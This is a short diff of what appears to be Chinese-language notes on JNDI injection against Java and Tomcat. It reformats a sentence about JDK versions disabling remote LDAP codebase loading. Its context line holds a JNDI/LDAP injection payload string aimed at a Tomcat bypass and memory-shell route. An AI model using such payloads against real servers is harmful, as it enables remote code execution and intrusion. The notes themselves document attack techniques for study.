@@ -10,7 +10,8 @@ jndi:ldap://127.0.0.1:1389/TomcatBypass <-----+  /M-EX-MS-TSMSFromJMXS/shell/LXB
 
 引用远程类加载方式打入。
 
-Oracle JDK 11.0.1, 8u191, 7u201, and 6u211及以后的版本，为了限制LDAP协议的JNDI利用，将系统属性com.sun.jndi.ldap.object.trustURLCodebase的默认值设置为false，即默认不允许LDAP从远程地址加载objectfactory类。
+Oracle JDK 11.0.1, 8u191, 7u201, and 6u211 及以后的版本，为了限制LDAP协议的JNDI利用，将系统属性
+com.sun.jndi.ldap.object.trustURLCodebase 的默认值设置为 false ，即默认不允许 LDAP 从远程地址加载 objectfactory 类。
 
 # ELProcessor
 
